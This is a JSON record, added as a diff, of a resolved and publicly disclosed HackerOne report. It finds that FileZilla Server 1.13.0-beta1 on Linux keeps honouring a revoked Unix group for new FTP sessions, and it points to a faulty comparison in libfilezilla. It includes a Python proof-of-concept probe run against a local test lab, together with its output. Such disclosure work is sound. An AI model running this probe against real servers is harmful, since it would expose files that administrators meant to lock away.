@@ -1,0 +1,125 @@
+{
+  "id": 4189761,
+  "global_id": "Z2lkOi8vaGFja2Vyb25lL1JlcG9ydC80MTg5NzYx",
+  "url": "https://hackerone.com/reports/4189761",
+  "title": "Revoked Unix group membership remains usable by new FileZilla Server FTP sessions",
+  "state": "Closed",
+  "substate": "resolved",
+  "severity_rating": "low",
+  "readable_substate": "Resolved",
+  "created_at": "2026-11-10T17:48:43.942Z",
+  "submitted_at": "2026-11-10T17:48:44.437Z",
+  "is_member_of_team?": false,
+  "is_organization_group_member?": false,
+  "is_triager?": false,
+  "reporter": {
+    "disabled": false,
+    "username": "yuvrajt",
+    "url": "/yuvrajt",
+    "profile_picture_urls": {
+      "small": "/assets/avatars/default-14ffa99f59cd01423c64904352cc130ffcb6a802eadfd11777a54485749e60f2.png"
+    },
+    "is_me?": false,
+    "cleared": true,
+    "verified": true,
+    "hackerone_triager": false,
+    "hacker_mediation": false
+  },
+  "team": {
+    "id": 36713,
+    "url": "https://hackerone.com/filezilla",
+    "handle": "filezilla",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/bzHM1r1anRyW7dJ7i7UsuQut/324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c",
+      "medium": "https://profile-photos.hackerone-user-content.com/variants/bzHM1r1anRyW7dJ7i7UsuQut/38973c35242c194573a0be49a81d17c030b6e6db028bdb8c8ac1a88c9451beca"
+    },
+    "permissions": [],
+    "submission_state": "paused",
+    "default_currency": "usd",
+    "awards_miles": false,
+    "offers_bounties": true,
+    "state": "public_mode",
+    "only_cleared_hackers": false,
+    "pentest_feature_enabled?": false,
+    "pentest_retesting_ends_at": null,
+    "profile": {
+      "name": "FileZilla",
+      "twitter_handle": "",
+      "website": "https://filezilla-project.org/",
+      "about": ""
+    }
+  },
+  "has_bounty?": true,
+  "can_view_team": true,
+  "can_view_report": true,
+  "is_external_bug": false,
+  "is_published": false,
+  "is_participant": false,
+  "has_collaborators": false,
+  "submitted_by_team_member": false,
+  "submitted_with_assistant": false,
+  "stage": 4,
+  "public": true,
+  "visibility": "full",
+  "cve_ids": [],
+  "singular_disclosure_disabled": false,
+  "disclosed_at": "2027-01-01T18:11:06.542Z",
+  "bug_reporter_agreed_on_going_public_at": "2026-12-02T18:11:03.202Z",
+  "team_member_agreed_on_going_public_at": null,
+  "comments_closed?": false,
+  "facebook_team?": false,
+  "team_private?": false,
+  "vulnerability_information": "# Revoked Unix group membership remains usable by new FileZilla Server FTP sessions\n\n**Asset:** FileZilla Server 1.13.0-beta1 on Linux. **Weakness:** stale authorization after a supplementary group change. **Prerequisites:** the server maps an FTP account to a Unix impersonation user; the user initially belongs to a group that grants access to a mounted file; an FTP session remains open when an administrator removes that membership.\n\n## Summary\n\nI reproduced this on the unmodified Linux 1.13.0-beta1 server binary. After removing the mapped Unix user from a group, the OS denied that user direct access to a group-protected file. A **new** FTPES login nevertheless downloaded the exact file bytes while an older FileZilla session remained open. Once the older session closed, a subsequent new login received `550 Permission denied` for the same file.\n\n## Reproduction\n\n1. Configure a local FileZilla Server FTPES listener and an FTP account mapped to a Unix user through the server's default impersonator. My isolated test used `127.0.0.1:33531`, FTP user `yuvrajt_attacker`, and Unix user `yuvrajt_os` (UID/GID 23000). The FTP account's read-enabled `/` mount pointed to `/tmp/fz-yuvrajt-impersonation-beta/files`.\n2. Give `yuvrajt_os` supplementary membership in group `yuvrajt_shared` (GID 23001). Create `files/secret.txt` containing `group-secret-beta-1130\\n`; set the directory to `root:23001` mode `750` and the file to `root:23001` mode `640`. I used a private mount namespace with bind-mounted `/etc/passwd` and `/etc/group` test copies, so the host's account database was unchanged.\n3. Start the server with its bundled 1.13.0-beta1 `filezilla-server-impersonator`. Establish FTPES session A, log in, select `PROT P`, and `RETR secret.txt`. It returns `226 Operation successful` and the exact marker bytes. Keep session A connected.\n4. Remove only `yuvrajt_os` from `yuvrajt_shared` in the namespace's group file. Confirm `id yuvrajt_os` now lists only GID 23000. Confirm a fresh process with UID/GID 23000 and no group 23001 receives `Permission denied` reading the same file.\n5. While A is still connected, establish an independent FTPES session B as the same FTP account. `RETR secret.txt` again returns `226 Operation successful` and `group-secret-beta-1130\\n`. The probe transcript (full probe-result.json below) also records a successful `NOOP` on B.\n6. Close A and B. Establish session C with the same credentials and request the same file. It now returns `550 Permission denied`.\n\nThe included probe script (full probe.py below) executes steps 3–6 against the configured local fixture. The result (full probe-result.json below) includes the before/after NSS output, direct OS denial, FTP responses, and exact file body. No other user's live data was accessed.\n\n## Impact and likely cause\n\nAn administrator's Unix group revocation does not promptly remove FileZilla access for newly authenticated FTP sessions while an earlier session keeps the shared impersonator backend alive. This can expose files protected by that Unix group to a still-valid FTP account. It does **not** demonstrate a bypass of FTP credentials or access to an unrelated FTP account.\n\nThe current libfilezilla source's `impersonation_token::operator==` compares `impl_->sup_groups_` with itself on both sides instead of comparing the other token's `op.impl_->sup_groups_` (`lib/impersonation.cpp:467`). A changed group list therefore compares equal and the cached impersonator can remain in use. The same source has the analogous issue in `operator<` at line 479. The beta binary's observed lifecycle matches that explanation.\n\n\n## Evidence: probe.py\n\n```python\nimport ftplib\nimport io\nimport json\nimport os\nimport ssl\nimport subprocess\nfrom pathlib import Path\n\nLAB = Path('/tmp/fz-yuvrajt-impersonation-beta')\nSECRET = Path('/tmp/fz-yuvrajt-impersonation-beta/files/secret.txt')\n\nclass F(ftplib.FTP_TLS):\n    def ntransfercmd(self, cmd, rest=None):\n        conn, size = ftplib.FTP.ntransfercmd(self, cmd, rest)\n        if self._prot_p:\n            conn = self.context.wrap_socket(conn, server_hostname=self.host, session=self.sock.session)\n        return conn, size\n\ndef login():\n    f = F(context=ssl._create_unverified_context(), timeout=8)\n    f.connect('127.0.0.1', 33531)\n    f.login('yuvrajt_attacker', 'yuvrajt-test-password')\n    f.prot_p()\n    return f\n\ndef read(f):\n    buf = io.BytesIO()\n    try:\n        reply = f.retrbinary('RETR secret.txt', buf.write)\n        return {'reply': reply, 'body': buf.getvalue().decode()}\n    except Exception as e:\n        return {'error': repr(e)}\n\ndef cmd(*args):\n    p = subprocess.run(args, text=True, capture_output=True, timeout=8)\n    return {'argv': args, 'rc': p.returncode, 'stdout': p.stdout, 'stderr': p.stderr}\n\ngroup_file = LAB / 'group.ns'\noriginal = group_file.read_text()\nassert 'yuvrajt_shared:x:23001:yuvrajt_os' in original\npid = subprocess.check_output(['pgrep', '-f', '^/tmp/fz-yuvrajt-impersonation-beta/server/bin/filezilla-server --config-dir=/tmp/fz-yuvrajt-impersonation-beta/config'], text=True).strip().splitlines()[0]\nout = {'server_pid': pid, 'before_nss': cmd('sudo', '-n', 'nsenter', '-t', pid, '-m', '--', 'id', 'yuvrajt_os')}\nf1 = login()\nout['old_session_initial'] = read(f1)\ntry:\n    with group_file.open('r+') as file:\n        file.seek(0)\n        file.write(original.replace('yuvrajt_shared:x:23001:yuvrajt_os', 'yuvrajt_shared:x:23001:'))\n        file.truncate()\n        file.flush()\n        os.fsync(file.fileno())\n    out['after_nss'] = cmd('sudo', '-n', 'nsenter', '-t', pid, '-m', '--', 'id', 'yuvrajt_os')\n    out['direct_os_access'] = cmd('sudo', '-n', 'nsenter', '-t', pid, '-m', '--', 'setpriv', '--reuid=23000', '--regid=23000', '--groups=23000', 'cat', str(SECRET))\n    f2 = login()\n    out['new_session_after_revocation'] = read(f2)\n    out['new_session_noop'] = f2.sendcmd('NOOP')\n    f2.close()\n    out['old_session_after_revocation'] = read(f1)\nfinally:\n    f1.close()\n    # Leave the revocation in place for independent checks on the same server.\nf3 = login()\nout['new_session_after_old_closed'] = read(f3)\nf3.close()\nprint(json.dumps(out, indent=2))\n(LAB / 'result.json').write_text(json.dumps(out, indent=2))\n```\n\n\n## Evidence: probe-result.json\n\n```json\n{\n  \"server_pid\": \"1204655\",\n  \"before_nss\": {\n    \"argv\": [\n      \"sudo\",\n      \"-n\",\n      \"nsenter\",\n      \"-t\",\n      \"1204655\",\n      \"-m\",\n      \"--\",\n      \"id\",\n      \"yuvrajt_os\"\n    ],\n    \"rc\": 0,\n    \"stdout\": \"uid=23000(yuvrajt_os) gid=23000(yuvrajt_os) groups=23000(yuvrajt_os),23001(yuvrajt_shared)\\n\",\n    \"stderr\": \"\"\n  },\n  \"old_session_initial\": {\n    \"reply\": \"226 Operation successful\",\n    \"body\": \"group-secret-beta-1130\\n\"\n  },\n  \"after_nss\": {\n    \"argv\": [\n      \"sudo\",\n      \"-n\",\n      \"nsenter\",\n      \"-t\",\n      \"1204655\",\n      \"-m\",\n      \"--\",\n      \"id\",\n      \"yuvrajt_os\"\n    ],\n    \"rc\": 0,\n    \"stdout\": \"uid=23000(yuvrajt_os) gid=23000(yuvrajt_os) groups=23000(yuvrajt_os)\\n\",\n    \"stderr\": \"\"\n  },\n  \"direct_os_access\": {\n    \"argv\": [\n      \"sudo\",\n      \"-n\",\n      \"nsenter\",\n      \"-t\",\n      \"1204655\",\n      \"-m\",\n      \"--\",\n      \"setpriv\",\n      \"--reuid=23000\",\n      \"--regid=23000\",\n      \"--groups=23000\",\n      \"cat\",\n      \"/tmp/fz-yuvrajt-impersonation-beta/files/secret.txt\"\n    ],\n    \"rc\": 1,\n    \"stdout\": \"\",\n    \"stderr\": \"cat: /tmp/fz-yuvrajt-impersonation-beta/files/secret.txt: Permission denied\\n\"\n  },\n  \"new_session_after_revocation\": {\n    \"reply\": \"226 Operation successful\",\n    \"body\": \"group-secret-beta-1130\\n\"\n  },\n  \"new_session_noop\": \"200 Noop ok.\",\n  \"old_session_after_revocation\": {\n    \"reply\": \"226 Operation successful\",\n    \"body\": \"group-secret-beta-1130\\n\"\n  },\n  \"new_session_after_old_closed\": {\n    \"error\": \"error_perm('550 Permission denied')\"\n  }\n}\n```\n\n## Impact\n\nAn administrator's Unix group revocation does not promptly remove FileZilla access for newly authenticated FTP sessions while an earlier session keeps the shared impersonator backend alive. This can expose files protected by that Unix group to a still-valid FTP account. It does **not** demonstrate a bypass of FTP credentials or access to an unrelated FTP account.",
+  "bounty_amount": "250.0",
+  "formatted_bounty": "$250",
+  "weakness": {
+    "id": 128,
+    "name": "Incorrect Authorization"
+  },
+  "original_report_id": null,
+  "original_report_url": null,
+  "attachments": [],
+  "allow_singular_disclosure_at": "2027-01-01T18:11:03.333Z",
+  "allow_singular_disclosure_after": -17815.801019403,
+  "singular_disclosure_allowed": true,
+  "vote_count": 8,
+  "voters": [
+    "yuvrajt",
+    "2026",
+    "audion",
+    "moka93",
+    "ikab",
+    "jewellsec",
+    "yodhack",
+    "rahasec"
+  ],
+  "severity": {
+    "rating": "low",
+    "author_type": "Team"
+  },
+  "structured_scope": {
+    "databaseId": 489666,
+    "asset_type": "SOURCE_CODE",
+    "asset_identifier": "https://filezilla-project.org/download.php?type=server&show_all=1",
+    "max_severity": "critical"
+  },
+  "abilities": {
+    "assignable_team_members": [],
+    "assignable_team_member_groups": [],
+    "can_view_ave_report?": false
+  },
+  "is_exploit_agent_supported?": false,
+  "is_linear_agent_ui_supported?": false,
+  "summaries": [
+    {
+      "category": "team",
+      "can_view?": true,
+      "can_create?": false
+    },
+    {
+      "category": "researcher",
+      "can_view?": true,
+      "can_create?": false
+    }
+  ]
+}
